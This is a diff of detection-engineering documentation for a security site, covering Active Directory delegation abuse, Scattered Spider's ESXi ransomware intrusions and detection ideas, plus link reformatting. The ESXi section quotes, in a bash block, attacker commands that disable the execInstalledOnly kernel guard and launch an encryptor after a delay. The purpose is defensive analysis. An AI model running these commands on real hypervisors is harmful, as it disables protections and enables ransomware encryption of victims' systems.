 - Watch 4742 for `%%2093`, unconstrained delegation turned on. A host with it is the landing point for [coercion](https://detection.studio/docs/deeper/coercion). Coerce a domain controller to it and the DC's TGT is cached there, which leads to [DCSync](https://detection.studio/docs/deeper/dcsync).
 - The same relay can write `msDS-KeyCredentialLink` instead ([shadow credentials](https://detection.studio/docs/deeper/shadow-credentials)) or target AD CS web enrollment ([AD CS abuse](https://detection.studio/docs/deeper/adcs-abuse)). KrbRelayUp supports both, so cover all three.
 
@@ -27317,7 +27656,14 @@ Source: https://detection.studio/docs/advanced/esxi-ransomware
 Scattered Spider (UNC3944, Octo Tempest) doesn't need an exploit for vSphere. The actor phones your help desk as an employee, gets a password reset, and finds the name of a vSphere admin on SharePoint or a wiki. Then it calls again as that admin. With those rights it adds an account to `ESX Admins`, logs in to vCenter, enables SSH on each ESXi host and resets root. The hypervisor has no EDR (endpoint detection and response) agent. The last steps run where your Windows telemetry can't see them.
 
 > [!FIELD] Google Threat Intelligence Group, 2025
-> UNC3944 pushed its encryptor to `/tmp` over SCP, powered off every VM with `vim-cmd`, and listed the VMs to skip in `list.txt`. It started the payload with `nohup sh -c 'sleep 14400 && /encrypt_.out -pass [REDACTED] -skip_vms /list.txt' &` and turned the kernel guard off with `esxcli system settings kernel set -s execInstalledOnly -v FALSE`, which applies after a reboot. Before encrypting, it powered off a domain controller, attached its disk to an orphaned VM and copied `NTDS.dit`.
+> UNC3944 pushed its encryptor to `/tmp` over SCP, powered off every VM with `vim-cmd`, and listed the VMs to skip in `list.txt`. It turned the kernel guard off, which applies after a reboot, and started the payload with a four-hour delay.
+>
+> ```bash
+> esxcli system settings kernel set -s execInstalledOnly -v FALSE
+> nohup sh -c 'sleep 14400 && /encrypt_.out -pass [REDACTED] -skip_vms /list.txt' &
+> ```
+>
+> Before encrypting, it powered off a domain controller, attached its disk to an orphaned VM and copied `NTDS.dit`.
 
 CISA's July 2025 update to advisory AA23-320A names DragonForce as the group's latest ransomware. It says DragonForce encrypts VMware ESXi servers. Microsoft reported in 2024 that Storm-0506, Storm-1175, Octo Tempest and Manatee Tempest used the `ESX Admins` group (CVE-2024-37085). It gave them full admin on domain-joined hosts before they deployed Akira or Black Basta. The [NTDS theft](https://detection.studio/docs/deeper/ntds) and [backup deletion](https://detection.studio/docs/deeper/shadow-copies) in these intrusions have their own pages.
 
@@ -27518,8 +27864,11 @@ Test this one first. The `vim.event` names come from Google's UNC3944 guidance a
 - Look for `nohup` with `sleep` in `shell.log`. A delayed start on a hypervisor has few admin uses, and UNC3944 waited four hours.
 - Count `vmsvc/power.off` per host per minute. One is a fix, twenty is an outage.
 - Chain `VmPoweredOffEvent` on a domain controller VM, a `VmReconfiguredEvent` on another VM that attaches its `.vmdk`, and `VmPoweredOnEvent` on the domain controller. It's the disk swap. After a clean shutdown, Windows also logs 6006 and 6005 inside the guest.
-- Alert when ESXi syslog stops or its target changes. SigmaHQ's syslog rule has the same logsource problem, and [log tampering](https://detection.studio/docs/deeper/log-tampering) and [silent hosts](https://detection.studio/docs/deeper/silent-hosts) cover the rest.
+- Alert when ESXi syslog stops or its target changes. SigmaHQ's syslog rule has the same logsource problem.
 - Turn on ESXi audit records (`Syslog.global.auditRecord.storageEnable`). They record a blocked binary's exit status `126` when `execInstalledOnly` stops an encryptor.
+
+- [Log tampering](https://detection.studio/docs/deeper/log-tampering): Logs that are cleared, emptied or switched off.
+- [Silent hosts](https://detection.studio/docs/deeper/silent-hosts): Hosts and forwarders that stop sending.
 
 ## Lab plan
 
@@ -27829,28 +28178,24 @@ The other [technique pages](https://detection.studio/docs/deeper/clickfix) take 
 
 ## Nation-state tradecraft
 
-<Cards>
-<Card title="Volt Typhoon living off the land" icon="shield" href="https://detection.studio/docs/advanced/volt-typhoon">Built-in tools on domain controllers and edge devices, caught by rare combinations per host and account.</Card>
-<Card title="Midnight Blizzard and OAuth apps" icon="shield" href="https://detection.studio/docs/advanced/midnight-blizzard">A sprayed test tenant, an over-privileged legacy app, then mailbox reads over EWS.</Card>
-<Card title="Kerberos delegation abuse" icon="shield" href="https://detection.studio/docs/advanced/delegation-abuse">New machine accounts, a written delegation attribute and S4U service tickets.</Card>
-</Cards>
+- [Volt Typhoon living off the land](https://detection.studio/docs/advanced/volt-typhoon): Built-in tools on domain controllers and edge devices, caught by rare combinations per host and account.
+- [Midnight Blizzard and OAuth apps](https://detection.studio/docs/advanced/midnight-blizzard): A sprayed test tenant, an over-privileged legacy app, then mailbox reads over EWS.
+- [Kerberos delegation abuse](https://detection.studio/docs/advanced/delegation-abuse): New machine accounts, a written delegation attribute and S4U service tickets.
 
 ## Infrastructure takeover
 
-<Cards>
-<Card title="SCCM abuse" icon="windows" href="https://detection.studio/docs/advanced/sccm-abuse">Policy secrets, coerced client push and deployments used for lateral movement.</Card>
-<Card title="ESXi ransomware" icon="windows" href="https://detection.studio/docs/advanced/esxi-ransomware">From a help desk call to vCenter, SSH on the hosts and every VM powered off.</Card>
-</Cards>
+- [SCCM abuse](https://detection.studio/docs/advanced/sccm-abuse): Policy secrets, coerced client push and deployments used for lateral movement.
+- [ESXi ransomware](https://detection.studio/docs/advanced/esxi-ransomware): From a help desk call to vCenter, SSH on the hosts and every VM powered off.
 
 ## Red team research
 
-<Cards>
-<Card title="Service creation over ntsvcs" icon="target" href="https://detection.studio/docs/advanced/ntsvcs-lateral-movement">PsExec-style lateral movement through the pipe alias that SigmaHQ's svcctl rule misses, with a staged binary renamed over WMI.</Card>
-</Cards>
+- [Service creation over ntsvcs](https://detection.studio/docs/advanced/ntsvcs-lateral-movement): PsExec-style lateral movement through the pipe alias that SigmaHQ's svcctl rule misses, with a staged binary renamed over WMI.
 
 ## Using a lab plan
 
-Each lab plan lists the steps, the telemetry each step should write and the rule on the page that should fire. You can run a plan yourself before the Labs results arrive. Record the events from your own lab, put them next to the rule as true positives, and gate merges on them as [Testing in CI](https://detection.studio/docs/detection-as-code/testing#events-to-test-with) shows. [Detection engineering in 2027](https://detection.studio/docs/testing#recorded-attacks) explains why recorded attacks beat hand-written events as test data.
+Each lab plan lists the steps, the telemetry each step should write and the rule on the page that should fire. You can run a plan yourself before the Labs results arrive. Record the events from your own lab, put them next to the rule as true positives, and gate merges on them as [Testing in CI](https://detection.studio/docs/detection-as-code/testing#events-to-test-with) shows.
+
+- [Recorded attacks](https://detection.studio/docs/testing#recorded-attacks): Why recorded attacks beat hand-written events as test data.
 
 
 # Changelog
@@ -27976,7 +28321,9 @@ detections/
     └── CODEOWNERS         # who reviews which folder
 ```
 
-Exclusions go in `filters/` and changed logic in a [fork](https://detection.studio/docs/detection-as-code/rule-packs#forking-an-upstream-rule), so an upgrade replaces one folder. [Testing and deployment](https://detection.studio/docs/detection-as-code/deployment) has the workflow for this layout, the same model as [Splunk](https://detection.studio/docs/splunk)'s [security_content](https://github.com/splunk/security_content) with its [attack_data](https://github.com/splunk/attack_data) recordings. [Managing rule packs](https://detection.studio/docs/detection-as-code/rule-packs) covers what goes in `rules/upstream/`.
+Exclusions go in `filters/` and changed logic in a [fork](https://detection.studio/docs/detection-as-code/rule-packs#forking-an-upstream-rule), so an upgrade replaces one folder. [Testing and deployment](https://detection.studio/docs/detection-as-code/deployment) has the workflow for this layout, the same model as [Splunk](https://detection.studio/docs/splunk)'s [security_content](https://github.com/splunk/security_content) with its [attack_data](https://github.com/splunk/attack_data) recordings.
+
+- [Managing rule packs](https://detection.studio/docs/detection-as-code/rule-packs): What goes in rules/upstream/, and how to upgrade it.
 
 ## Rule metadata
 
